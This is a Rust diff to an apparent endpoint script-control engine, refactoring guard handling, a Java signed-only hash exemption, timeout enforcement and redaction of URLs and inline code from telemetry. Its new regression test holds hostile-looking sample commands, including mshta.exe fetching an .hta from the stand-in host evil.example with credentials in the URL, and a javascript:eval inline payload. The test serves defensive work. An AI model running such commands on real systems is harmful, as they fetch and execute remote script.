@@ -4,10 +4,11 @@
 #![forbid(unsafe_code)]
 
 use std::collections::BTreeMap;
-use std::time::Instant;
+use std::time::{Duration, Instant};
 
 use palisade_core::path::VolumeMap;
 use palisade_fileid::identity::FileIdentity;
+use palisade_fileid::script::jar::JarSigningState;
 use palisade_policy::context::{EvaluationContext, ProcessContext, UserContext};
 use palisade_policy::decision::{Outcome, ReasonCode, TraceId};
 use palisade_policy::evaluate::{Evaluator, Subject};
@@ -15,7 +16,7 @@ use palisade_policy::facts::{
     ObjectFacts, PathFact, PathVariables, SignatureSource, SignerFact, SignerStatus,
 };
 use palisade_policy::mode::DeviceState;
-use palisade_policy::model::{ControlLevel, Field, ObjectType, ScriptKind};
+use palisade_policy::model::{ControlLevel, Field, Mode, ObjectType, ScriptKind};
 use palisade_policy::scripts::{
     CmdMode, EffectiveScriptMode, JavaMode, PythonMode, ScriptSettings, ScriptTypeId, TargetKind,
 };
@@ -23,9 +24,9 @@ use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
 
 use super::adapters::{
-    AdapterAction, AdapterGuardFinding, AdapterVerdictInput, EnforcementSurface, GuardSeverity,
-    ObfuscationFlag, ScriptAdapterRegistry, ScriptInvocation, ScriptTarget, TimeoutAction,
-    TimeoutPolicy, enforce_common,
+    AdapterAction, AdapterExtraction, AdapterGuardFinding, AdapterVerdictInput, EnforcementSurface,
+    GuardSeverity, ObfuscationFlag, ScriptAdapter, ScriptAdapterRegistry, ScriptInvocation,
+    ScriptTarget, TimeoutAction, TimeoutPolicy, enforce_common,
 };
 use crate::facts::from_identity;
 
@@ -466,54 +467,33 @@ impl ScriptFactsBridge {
         let deadline = self.timeout.duration();
 
         let extraction = adapter.extract(invocation, proc_match);
-        let mut guard_findings = adapter.evaluate_policy_guards(invocation, &extraction, settings);
+        let mut base_guard_findings =
+            adapter.evaluate_policy_guards(invocation, &extraction, settings);
+        sanitize_guard_reasons(&mut base_guard_findings, &extraction.targets);
+
         let primary_type = extraction.targets.first().map_or_else(
             || adapter.default_script_type().to_owned(),
             |t| t.script_type.clone(),
         );
         let effective_mode = resolve_mode(settings, &primary_type);
+        let timeout_effective_mode =
+            strictest_affected_mode(settings, &primary_type, &extraction.targets);
 
         let context = build_script_evaluation_context(invocation);
 
-        // Honor explicit hash-allowlist exemption in `JavaMode::SignedOnly` (#98):
-        // only an explicit hash-based allow match on supplied JAR bytes exempts
-        // `java.unsigned_or_invalid_jar`; an ordinary path allow never bypasses it.
-        if settings.java.mode == JavaMode::SignedOnly
-            && guard_findings
-                .iter()
-                .any(|g| g.guard_id == "java.unsigned_or_invalid_jar")
-        {
-            let all_jar_targets_hash_allowed = extraction
-                .targets
-                .iter()
-                .filter(|t| {
-                    t.kind == TargetKind::File
-                        && (t
-                            .resolved_path
-                            .as_deref()
-                            .is_some_and(|p| p.to_ascii_lowercase().ends_with(".jar"))
-                            || t.raw.to_ascii_lowercase().ends_with(".jar"))
-                })
-                .all(|t| {
-                    // Require actual bytes to have been hashed (not merely an unchecked path).
-                    let Some(sha) = t.content_hash.as_deref() else {
-                        return false;
-                    };
-                    let hash_only_facts = ObjectFacts::new().with(Field::HashSha256, sha);
-                    let subj = Subject {
-                        object_type: ObjectType::Script(ScriptKind::Java),
-                        facts: &hash_only_facts,
-                        variables,
-                        context: &context,
-                    };
-                    evaluator
-                        .evaluate_in(&subj, device_state, trace_id)
-                        .is_some_and(|d| !d.outcome().stops() && d.matched_rule().is_some())
-                });
-            if all_jar_targets_hash_allowed {
-                guard_findings.retain(|g| g.guard_id != "java.unsigned_or_invalid_jar");
-            }
-        }
+        let mut active_evaluator = evaluator;
+        let mut second_look_performed = false;
+        let mut guard_findings = base_guard_findings.clone();
+        apply_java_signed_only_hash_exemption(
+            &mut guard_findings,
+            &extraction,
+            settings,
+            active_evaluator,
+            variables,
+            &context,
+            device_state,
+            trace_id,
+        );
 
         let attribution = ScriptAttribution {
             adapter_id: extraction.adapter_id.clone(),
@@ -555,47 +535,43 @@ impl ScriptFactsBridge {
 
         // Evaluate EVERY guard finding's effective mode so an audit-mode guard never hides
         // an enforcing guard or skips target enforcement.
-        let mut strongest_stopping_guard: Option<(
-            bool,
-            &AdapterGuardFinding,
-            EffectiveScriptMode,
-            AdapterAction,
-        )> = None;
-        let mut audit_guard_candidate: Option<(
-            &AdapterGuardFinding,
-            EffectiveScriptMode,
-            AdapterAction,
-        )> = None;
+        let (mut strongest_stopping_guard, mut audit_guard_candidate) =
+            classify_guards(adapter.as_ref(), &guard_findings, settings, self.surface);
 
-        for guard in &guard_findings {
-            let guard_mode = resolve_mode(settings, &guard.script_type);
-            let action = adapter.enforce(
-                AdapterVerdictInput::Deny {
-                    rule_id: Some(guard.guard_id.clone()),
-                    reason: guard.reason.clone(),
-                    custom_message: None,
-                },
-                guard_mode,
-                self.surface,
-            );
-            let outcome = outcome_from_action(&action);
-            if outcome.stops_execution() {
-                let replace = match &strongest_stopping_guard {
-                    None => true,
-                    Some((prev_mandatory, _, _, _)) => !prev_mandatory && guard.mandatory_block,
-                };
-                if replace {
-                    strongest_stopping_guard =
-                        Some((guard.mandatory_block, guard, guard_mode, action));
-                }
-            } else if outcome == ScriptDecisionOutcome::WouldBlock
-                && audit_guard_candidate.is_none()
-            {
-                audit_guard_candidate = Some((guard, guard_mode, action));
+        // Mandatory stopping guards deny immediately; non-mandatory stopping guards
+        // (such as policy-dependent `java.unsigned_or_invalid_jar`) get a second-look
+        // policy refresh first so newly approved hashes can take effect.
+        if let Some((is_mandatory, _, _, _)) = strongest_stopping_guard
+            && !is_mandatory
+            && let Some(refresh_fn) = second_look
+        {
+            let refreshed_eval = refresh_fn();
+            if started.elapsed() >= deadline {
+                return self.decide_timeout(invocation, &primary_type, timeout_effective_mode);
+            }
+            if let Some(fresh_eval) = refreshed_eval {
+                second_look_performed = true;
+                active_evaluator = fresh_eval;
+                guard_findings = base_guard_findings.clone();
+                apply_java_signed_only_hash_exemption(
+                    &mut guard_findings,
+                    &extraction,
+                    settings,
+                    active_evaluator,
+                    variables,
+                    &context,
+                    device_state,
+                    trace_id,
+                );
+                let reclassified =
+                    classify_guards(adapter.as_ref(), &guard_findings, settings, self.surface);
+                strongest_stopping_guard = reclassified.0;
+                audit_guard_candidate = reclassified.1;
             }
         }
 
-        if let Some((_, guard, guard_mode, action)) = strongest_stopping_guard {
+        if let Some((_, guard_idx, guard_mode, action)) = strongest_stopping_guard {
+            let guard = &guard_findings[guard_idx];
             let outcome = outcome_from_action(&action);
             let script_type = guard.script_type.clone();
             let guard_id = guard.guard_id.clone();
@@ -611,62 +587,107 @@ impl ScriptFactsBridge {
                 obfuscation_flags,
                 attribution,
                 target_verdicts: Vec::new(),
-                second_look_performed: false,
+                second_look_performed,
             };
         }
 
         if started.elapsed() >= deadline {
-            return self.decide_timeout(invocation, &primary_type, effective_mode);
+            return self.decide_timeout(invocation, &primary_type, timeout_effective_mode);
         }
 
-        let mut target_verdicts = evaluate_targets(
+        let Ok(mut target_verdicts) = evaluate_targets(
             &extraction.targets,
             target_identities,
             settings,
-            evaluator,
+            active_evaluator,
             variables,
             volumes,
             &context,
             device_state,
             trace_id,
-        );
+            started,
+            deadline,
+        ) else {
+            return self.decide_timeout(invocation, &primary_type, timeout_effective_mode);
+        };
 
-        if started.elapsed() >= deadline {
-            return self.decide_timeout(invocation, &primary_type, effective_mode);
-        }
-
-        let mut second_look_performed = false;
-        let has_mandatory_deny = target_verdicts.iter().any(|v| v.is_mandatory_deny);
-        let has_ordinary_deny = !has_mandatory_deny
+        // Only a mandatory verdict that actually STOPS execution suppresses second-look
+        // refresh; an Audit-mode mandatory hit (`WouldBlock`) must not suppress refresh
+        // for an ordinary Enforce deny.
+        let has_mandatory_blocking_deny = target_verdicts
+            .iter()
+            .any(|v| v.is_mandatory_deny && v.outcome.stops_execution());
+        let has_ordinary_deny = !has_mandatory_blocking_deny
             && target_verdicts.iter().any(|v| {
                 matches!(
                     v.outcome,
                     ScriptDecisionOutcome::Blocked | ScriptDecisionOutcome::WouldBlock
                 )
             });
-        if has_ordinary_deny
+        if !second_look_performed
+            && has_ordinary_deny
             && let Some(refresh_fn) = second_look
-            && let Some(fresh_eval) = refresh_fn()
         {
+            let refreshed_eval = refresh_fn();
             if started.elapsed() >= deadline {
-                return self.decide_timeout(invocation, &primary_type, effective_mode);
+                return self.decide_timeout(invocation, &primary_type, timeout_effective_mode);
             }
-            second_look_performed = true;
-            let refreshed = evaluate_targets(
-                &extraction.targets,
-                target_identities,
-                settings,
-                fresh_eval,
-                variables,
-                volumes,
-                &context,
-                device_state,
-                trace_id,
-            );
-            if started.elapsed() >= deadline {
-                return self.decide_timeout(invocation, &primary_type, effective_mode);
+            if let Some(fresh_eval) = refreshed_eval {
+                second_look_performed = true;
+                // Recompute policy-dependent guard exemptions against the SAME refreshed
+                // evaluator snapshot before replacing target verdicts.
+                guard_findings = base_guard_findings;
+                apply_java_signed_only_hash_exemption(
+                    &mut guard_findings,
+                    &extraction,
+                    settings,
+                    fresh_eval,
+                    variables,
+                    &context,
+                    device_state,
+                    trace_id,
+                );
+                let (refreshed_stop, refreshed_audit) =
+                    classify_guards(adapter.as_ref(), &guard_findings, settings, self.surface);
+                audit_guard_candidate = refreshed_audit;
+                if let Some((_, guard_idx, guard_mode, action)) = refreshed_stop {
+                    let guard = &guard_findings[guard_idx];
+                    let outcome = outcome_from_action(&action);
+                    let script_type = guard.script_type.clone();
+                    let guard_id = guard.guard_id.clone();
+                    let guard_reason = guard.reason.clone();
+                    return ScriptAdapterDecision {
+                        outcome,
+                        action,
+                        script_type,
+                        effective_mode: guard_mode,
+                        matched_rule_id: Some(guard_id),
+                        matched_rule_name: Some(guard_reason),
+                        guard_findings,
+                        obfuscation_flags,
+                        attribution,
+                        target_verdicts: Vec::new(),
+                        second_look_performed,
+                    };
+                }
+
+                let Ok(refreshed) = evaluate_targets(
+                    &extraction.targets,
+                    target_identities,
+                    settings,
+                    fresh_eval,
+                    variables,
+                    volumes,
+                    &context,
+                    device_state,
+                    trace_id,
+                    started,
+                    deadline,
+                ) else {
+                    return self.decide_timeout(invocation, &primary_type, timeout_effective_mode);
+                };
+                target_verdicts = refreshed;
             }
-            target_verdicts = refreshed;
         }
 
         // Worst verdict across all targets wins (e.g. an unapproved .mst transform blocks
@@ -701,7 +722,8 @@ impl ScriptFactsBridge {
         }
 
         // No stopping target verdict: honor any audit-mode guard candidate before target audit.
-        if let Some((guard, guard_mode, action)) = audit_guard_candidate {
+        if let Some((guard_idx, guard_mode, action)) = audit_guard_candidate {
+            let guard = &guard_findings[guard_idx];
             let script_type = guard.script_type.clone();
             let guard_id = guard.guard_id.clone();
             let guard_reason = guard.reason.clone();
@@ -766,6 +788,207 @@ impl ScriptFactsBridge {
     }
 }
 
+type StoppingGuardHit = (bool, usize, EffectiveScriptMode, AdapterAction);
+type AuditGuardHit = (usize, EffectiveScriptMode, AdapterAction);
+
+fn classify_guards(
+    adapter: &dyn ScriptAdapter,
+    guard_findings: &[AdapterGuardFinding],
+    settings: &ScriptSettings,
+    surface: EnforcementSurface,
+) -> (Option<StoppingGuardHit>, Option<AuditGuardHit>) {
+    let mut strongest_stopping: Option<StoppingGuardHit> = None;
+    let mut audit_candidate: Option<AuditGuardHit> = None;
+
+    for (idx, guard) in guard_findings.iter().enumerate() {
+        let guard_mode = resolve_mode(settings, &guard.script_type);
+        let action = adapter.enforce(
+            AdapterVerdictInput::Deny {
+                rule_id: Some(guard.guard_id.clone()),
+                reason: guard.reason.clone(),
+                custom_message: None,
+            },
+            guard_mode,
+            surface,
+        );
+        let outcome = outcome_from_action(&action);
+        if outcome.stops_execution() {
+            let replace = match &strongest_stopping {
+                None => true,
+                Some((prev_mandatory, _, _, _)) => !prev_mandatory && guard.mandatory_block,
+            };
+            if replace {
+                strongest_stopping = Some((guard.mandatory_block, idx, guard_mode, action));
+            }
+        } else if outcome == ScriptDecisionOutcome::WouldBlock && audit_candidate.is_none() {
+            audit_candidate = Some((idx, guard_mode, action));
+        }
+    }
+    (strongest_stopping, audit_candidate)
+}
+
+/// Removes `java.unsigned_or_invalid_jar` in `JavaMode::SignedOnly` ONLY when every
+/// `.jar` target that failed signature verification has an explicit affirmative
+/// hash-based `Allow` approval for its supplied SHA-256 digest (#98).
+///
+/// Validly signed JARs satisfy `SignedOnly` without requiring a hash exception.
+/// Catch-all allows, audit-mode denies, `AllowedAudit`, and `AllowedOverride`
+/// NEVER qualify as an explicit hash approval.
+#[allow(clippy::too_many_arguments)]
+fn apply_java_signed_only_hash_exemption(
+    guard_findings: &mut Vec<AdapterGuardFinding>,
+    extraction: &AdapterExtraction,
+    settings: &ScriptSettings,
+    evaluator: &Evaluator<'_>,
+    variables: &PathVariables,
+    context: &EvaluationContext,
+    device_state: &DeviceState,
+    trace_id: TraceId,
+) {
+    if settings.java.mode != JavaMode::SignedOnly
+        || !guard_findings
+            .iter()
+            .any(|g| g.guard_id == "java.unsigned_or_invalid_jar")
+    {
+        return;
+    }
+
+    let enforce_state = DeviceState {
+        mode: Mode::Enforce,
+        connectivity: device_state.connectivity,
+        session: None,
+        lockdown: device_state.lockdown,
+    };
+
+    let all_unsigned_jars_explicitly_hash_allowed = extraction
+        .targets
+        .iter()
+        .filter(|t| {
+            t.kind == TargetKind::File
+                && (t
+                    .resolved_path
+                    .as_deref()
+                    .is_some_and(|p| p.to_ascii_lowercase().ends_with(".jar"))
+                    || t.raw.to_ascii_lowercase().ends_with(".jar"))
+        })
+        // Validly signed JARs already satisfy SignedOnly without a hash rule.
+        .filter(|t| {
+            !t.jar_report
+                .as_ref()
+                .is_some_and(|r| r.signing_state == JarSigningState::Valid)
+        })
+        .all(|t| {
+            let Some(sha) = t.content_hash.as_deref() else {
+                return false;
+            };
+            is_explicit_hash_allow(evaluator, sha, variables, context, &enforce_state, trace_id)
+        });
+
+    if all_unsigned_jars_explicitly_hash_allowed {
+        guard_findings.retain(|g| g.guard_id != "java.unsigned_or_invalid_jar");
+    }
+}
+
+/// Verifies that `evaluator` returns an enforced `Outcome::Allowed` via
+/// `ReasonCode::ExplicitAllow` specifically for `sha`, and that the same rule does
+/// NOT match a distinct digest (blocking catch-all `Allow` bypasses).
+fn is_explicit_hash_allow(
+    evaluator: &Evaluator<'_>,
+    sha: &str,
+    variables: &PathVariables,
+    context: &EvaluationContext,
+    enforce_state: &DeviceState,
+    trace_id: TraceId,
+) -> bool {
+    let hash_only_facts = ObjectFacts::new().with(Field::HashSha256, sha);
+    let subj = Subject {
+        object_type: ObjectType::Script(ScriptKind::Java),
+        facts: &hash_only_facts,
+        variables,
+        context,
+    };
+    let Some(dec) = evaluator.evaluate_in(&subj, enforce_state, trace_id) else {
+        return false;
+    };
+    if dec.outcome() != Outcome::Allowed || dec.reason_code() != ReasonCode::ExplicitAllow {
+        return false;
+    }
+    let Some(matched_rule) = dec.matched_rule() else {
+        return false;
+    };
+
+    // Differential check: flip the first hex nibble of `sha` and verify the same
+    // rule does NOT match an unrelated digest (rejects catch-all or context-only allows).
+    let mut alt_sha = String::with_capacity(sha.len());
+    let mut chars = sha.chars();
+    if let Some(first) = chars.next() {
+        alt_sha.push(if first == '0' { '1' } else { '0' });
+        alt_sha.push_str(chars.as_str());
+    } else {
+        return false;
+    }
+    let alt_facts = ObjectFacts::new().with(Field::HashSha256, &alt_sha);
+    let alt_subj = Subject {
+        object_type: ObjectType::Script(ScriptKind::Java),
+        facts: &alt_facts,
+        variables,
+        context,
+    };
+    if let Some(alt_dec) = evaluator.evaluate_in(&alt_subj, enforce_state, trace_id)
+        && alt_dec.outcome() == Outcome::Allowed
+        && alt_dec.matched_rule() == Some(matched_rule)
+    {
+        return false;
+    }
+    true
+}
+
+fn strictest_affected_mode(
+    settings: &ScriptSettings,
+    primary_type: &str,
+    targets: &[ScriptTarget],
+) -> EffectiveScriptMode {
+    let mut strictest = resolve_mode(settings, primary_type);
+    for t in targets {
+        let m = resolve_mode(settings, &t.script_type);
+        if mode_rank(m) > mode_rank(strictest) {
+            strictest = m;
+        }
+    }
+    strictest
+}
+
+const fn mode_rank(m: EffectiveScriptMode) -> u8 {
+    match m {
+        EffectiveScriptMode::Disabled => 0,
+        EffectiveScriptMode::Audit => 1,
+        EffectiveScriptMode::Enforce => 2,
+    }
+}
+
+fn sanitize_guard_reasons(guards: &mut [AdapterGuardFinding], targets: &[ScriptTarget]) {
+    let replacements: Vec<(&str, String)> = targets
+        .iter()
+        .filter(|t| {
+            matches!(
+                t.kind,
+                TargetKind::InlineCode | TargetKind::ProtocolScript | TargetKind::Url
+            ) && !t.raw.is_empty()
+        })
+        .map(|t| (t.raw.as_str(), telemetry_target_label(t)))
+        .collect();
+    if replacements.is_empty() {
+        return;
+    }
+    for guard in guards {
+        for (raw, safe) in &replacements {
+            if guard.reason.contains(raw) {
+                guard.reason = guard.reason.replace(raw, safe);
+            }
+        }
+    }
+}
+
 #[allow(clippy::too_many_arguments)]
 fn evaluate_targets(
     targets: &[ScriptTarget],
@@ -777,9 +1000,14 @@ fn evaluate_targets(
     context: &EvaluationContext,
     device_state: &DeviceState,
     trace_id: TraceId,
-) -> Vec<TargetEvaluationVerdict> {
+    started: Instant,
+    deadline: Duration,
+) -> Result<Vec<TargetEvaluationVerdict>, ()> {
     let mut verdicts = Vec::with_capacity(targets.len());
     for target in targets {
+        if started.elapsed() >= deadline {
+            return Err(());
+        }
         let label = telemetry_target_label(target);
         let eff = resolve_mode(settings, &target.script_type);
         if eff == EffectiveScriptMode::Disabled {
@@ -876,7 +1104,7 @@ fn evaluate_targets(
             reason,
         });
     }
-    verdicts
+    Ok(verdicts)
 }
 
 fn telemetry_target_label(target: &ScriptTarget) -> String {
@@ -891,8 +1119,32 @@ fn telemetry_target_label(target: &ScriptTarget) -> String {
             "[protocol_script:sha256:{}]",
             sha256_prefix8(target.raw.as_bytes())
         ),
+        TargetKind::Url => sanitize_url_for_telemetry(&target.raw),
         _ => target.raw.clone(),
     }
+}
+
+/// Strips userinfo (`user:pass@`), query (`?...`), and fragment (`#...`) from a URL
+/// before placing it in exportable telemetry or guard diagnostic labels.
+fn sanitize_url_for_telemetry(raw: &str) -> String {
+    let trimmed = raw.trim().trim_matches('"');
+    let Some(scheme_pos) = trimmed.find("://") else {
+        // Fallback: strip query/fragment even on schemeless forms.
+        let end = trimmed.find(['?', '#']).unwrap_or(trimmed.len());
+        return trimmed[..end].to_owned();
+    };
+    let scheme_prefix = &trimmed[..scheme_pos + 3];
+    let rest = &trimmed[scheme_pos + 3..];
+    let no_qf = &rest[..rest.find(['?', '#']).unwrap_or(rest.len())];
+    let (authority, path) = match no_qf.find(['/', '\\']) {
+        Some(idx) => (&no_qf[..idx], &no_qf[idx..]),
+        None => (no_qf, ""),
+    };
+    let clean_authority = match authority.rfind('@') {
+        Some(at) => &authority[at + 1..],
+        None => authority,
+    };
+    format!("{scheme_prefix}{clean_authority}{path}")
 }
 
 fn sha256_prefix8(bytes: &[u8]) -> String {
@@ -1353,5 +1605,158 @@ mod tests {
             None,
         );
         assert_eq!(jar_dec.outcome, ScriptDecisionOutcome::Allowed);
+    }
+
+    #[test]
+    fn regression_java_second_look_audit_guard_url_redaction_and_refresh_timeout() {
+        let bridge = ScriptFactsBridge::builtin();
+        let enforce_state = DeviceState {
+            mode: Mode::Enforce,
+            connectivity: Connectivity::Connected,
+            session: None,
+            lockdown: false,
+        };
+        let audit_state = DeviceState {
+            mode: Mode::Audit,
+            connectivity: Connectivity::Connected,
+            session: None,
+            lockdown: false,
+        };
+        let settings = ScriptSettings {
+            mode: ScriptMasterMode::Enforce,
+            ..Default::default()
+        };
+
+        // 1. Audit mode policy with no matching hash must NOT clear `java.unsigned_or_invalid_jar`.
+        let stale_pol = policy_allowing_sha(&"0".repeat(64));
+        let stale_eval = Evaluator::new(&stale_pol).unwrap();
+        let jar_bytes = b"PK\x03\x04unsigned-jar-for-audit-check".to_vec();
+        let jar_sha = {
+            use sha2::Digest as _;
+            let d = sha2::Sha256::digest(&jar_bytes);
+            d.iter().map(|b| format!("{b:02x}")).collect::<String>()
+        };
+        let mut java_settings = settings.clone();
+        java_settings.java.mode = palisade_policy::scripts::JavaMode::SignedOnly;
+        let mut jar_inv = ScriptInvocation {
+            pid: 720,
+            image_path: r"C:\Java\bin\java.exe".to_owned(),
+            command_line: r"java.exe -jar C:\Apps\audit.jar".to_owned(),
+            ..Default::default()
+        };
+        jar_inv
+            .target_bytes
+            .insert(r"C:\Apps\audit.jar".to_owned(), jar_bytes);
+        let audit_dec = bridge.evaluate(
+            &jar_inv,
+            &BTreeMap::new(),
+            &java_settings,
+            &stale_eval,
+            &PathVariables::new(),
+            &VolumeMap::default(),
+            &audit_state,
+            TraceId([7; 16]),
+            None,
+        );
+        assert!(
+            audit_dec
+                .guard_findings
+                .iter()
+                .any(|g| g.guard_id == "java.unsigned_or_invalid_jar"),
+            "audit-mode deny must not clear SignedOnly guard"
+        );
+
+        // 2. Non-mandatory `java.unsigned_or_invalid_jar` triggers second-look refresh
+        //    and re-checks hash exception against the refreshed policy.
+        let fresh_pol = policy_allowing_sha(&jar_sha);
+        let fresh_eval = Evaluator::new(&fresh_pol).unwrap();
+        let refresh_ok = || Some(&fresh_eval);
+        let second_look_dec = bridge.evaluate(
+            &jar_inv,
+            &BTreeMap::new(),
+            &java_settings,
+            &stale_eval,
+            &PathVariables::new(),
+            &VolumeMap::default(),
+            &enforce_state,
+            TraceId([8; 16]),
+            Some(&refresh_ok),
+        );
+        assert!(second_look_dec.second_look_performed);
+        assert_eq!(second_look_dec.outcome, ScriptDecisionOutcome::Allowed);
+
+        // 3. Serialized decision strips URL credentials/query AND inline protocol source
+        //    from telemetry, target verdicts, AND guard reasons.
+        let secret_url_inv = ScriptInvocation {
+            pid: 721,
+            image_path: r"C:\Windows\System32\mshta.exe".to_owned(),
+            command_line: "mshta.exe https://alice:TopSecretPw@evil.example/a.hta?tok=LeakTok"
+                .to_owned(),
+            ..Default::default()
+        };
+        let url_dec = bridge.evaluate(
+            &secret_url_inv,
+            &BTreeMap::new(),
+            &settings,
+            &stale_eval,
+            &PathVariables::new(),
+            &VolumeMap::default(),
+            &enforce_state,
+            TraceId([9; 16]),
+            None,
+        );
+        let json = serde_json::to_string(&url_dec).unwrap();
+        assert!(!json.contains("TopSecretPw"), "URL password leaked: {json}");
+        assert!(!json.contains("LeakTok"), "URL query leaked: {json}");
+
+        let proto_inv = ScriptInvocation {
+            pid: 722,
+            image_path: r"C:\Windows\System32\mshta.exe".to_owned(),
+            command_line: "mshta.exe javascript:eval('HiddenInlineSecret99')".to_owned(),
+            ..Default::default()
+        };
+        let proto_dec = bridge.evaluate(
+            &proto_inv,
+            &BTreeMap::new(),
+            &settings,
+            &stale_eval,
+            &PathVariables::new(),
+            &VolumeMap::default(),
+            &enforce_state,
+            TraceId([10; 16]),
+            None,
+        );
+        let proto_json = serde_json::to_string(&proto_dec).unwrap();
+        assert!(
+            !proto_json.contains("HiddenInlineSecret99"),
+            "inline source leaked in serialized decision: {proto_json}"
+        );
+
+        // 4. Refresh closure exceeding timeout budget fails closed even when returning None.
+        let slow_bridge = ScriptFactsBridge::builtin()
+            .with_timeout(TimeoutPolicy::new(250, TimeoutAction::FailClosed));
+        let slow_refresh = || {
+            std::thread::sleep(std::time::Duration::from_millis(270));
+            None
+        };
+        let wsh_inv = ScriptInvocation {
+            pid: 723,
+            image_path: r"C:\Windows\System32\wscript.exe".to_owned(),
+            command_line: r"wscript.exe C:\Temp\unknown.vbs".to_owned(),
+            is_admin: true,
+            ..Default::default()
+        };
+        let timed_out = slow_bridge.evaluate(
+            &wsh_inv,
+            &BTreeMap::new(),
+            &settings,
+            &stale_eval,
+            &PathVariables::new(),
+            &VolumeMap::default(),
+            &enforce_state,
+            TraceId([11; 16]),
+            Some(&slow_refresh),
+        );
+        assert_eq!(timed_out.outcome, ScriptDecisionOutcome::TimeoutBlocked);
     }
 }
